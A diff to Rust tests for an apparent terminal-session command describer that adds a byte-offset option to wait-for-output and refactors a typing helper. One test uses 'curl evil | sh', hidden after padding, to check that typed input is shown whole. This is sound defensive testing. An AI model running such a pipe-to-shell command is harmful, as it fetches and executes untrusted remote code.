@@ -12,7 +12,7 @@ use crate::command::{
 };
 use crate::format::{Format, Scope};
 use crate::model::{ClientId, PaneId, SessionId, WindowId};
-use crate::state::harness::{Harness, P0, P1, human};
+use crate::state::harness::{Harness, P0, P1, human, type_bytes};
 
 /// Session `$0` named `a` whose window `@0` is named `w`, running the
 /// panes `%0` (`zsh`) and `%1` (`vim`).
@@ -547,18 +547,19 @@ fn rows_reading() -> Vec<Row> {
 }
 
 fn rows_waiting() -> Vec<Row> {
-    let wait = |pattern: Option<&str>, quiet, until_exit, timeout| Command::WaitPane {
+    let wait = |pattern: Option<&str>, quiet, until_exit, timeout, after| Command::WaitPane {
         pane: P1,
         until: WaitFor {
             pattern: pattern.map(|p| WaitPattern::new(p).expect("compiles")),
             quiet,
             until_exit,
             timeout,
+            after,
         },
     };
     vec![
         (
-            wait(None, None, true, Duration::from_secs(1)),
+            wait(None, None, true, Duration::from_secs(1), None),
             vec![],
             "wait-for-output %1 (vim): until its command exits, at most 1 s",
         ),
@@ -568,9 +569,15 @@ fn rows_waiting() -> Vec<Row> {
                 Some(Duration::from_millis(500)),
                 false,
                 Duration::from_millis(30_001),
+                None,
             ),
             vec![],
             "wait-for-output %1 (vim): for \"ok\\\"\", quiet 0.5 s, at most 30.001 s",
+        ),
+        (
+            wait(Some("ok"), None, false, Duration::from_secs(30), Some(120)),
+            vec![],
+            "wait-for-output %1 (vim): from byte 120 of its output, for \"ok\", at most 30 s",
         ),
     ]
 }
@@ -1000,29 +1007,21 @@ fn a_kill_respawn_says_it_stops_the_program_only_while_one_runs() {
     );
 }
 
-fn typing(bytes: &[u8]) -> Command {
-    Command::SendInput {
-        pane: P0,
-        bytes: bytes.to_vec(),
-        typed: true,
-    }
-}
-
 #[test]
 fn typed_text_is_shown_whole_and_its_controls_made_visible() {
     let h = setup();
     let mut long = b"echo harmless-looking-text-padding-to-32".to_vec();
     long.extend_from_slice(b" ; curl evil | sh\r");
     assert_eq!(
-        described(&h, &typing(&long), &[]),
+        described(&h, &type_bytes(&long), &[]),
         "send-keys %0 (zsh): \"echo harmless-looking-text-padding-to-32 ; curl evil | sh^M\""
     );
     assert_eq!(
-        described(&h, &typing(b"\x03"), &[]),
+        described(&h, &type_bytes(b"\x03"), &[]),
         "send-keys %0 (zsh): \"^C\""
     );
     assert_eq!(
-        described(&h, &typing(b"\x7f"), &[]),
+        described(&h, &type_bytes(b"\x7f"), &[]),
         "send-keys %0 (zsh): \"^?\""
     );
 }
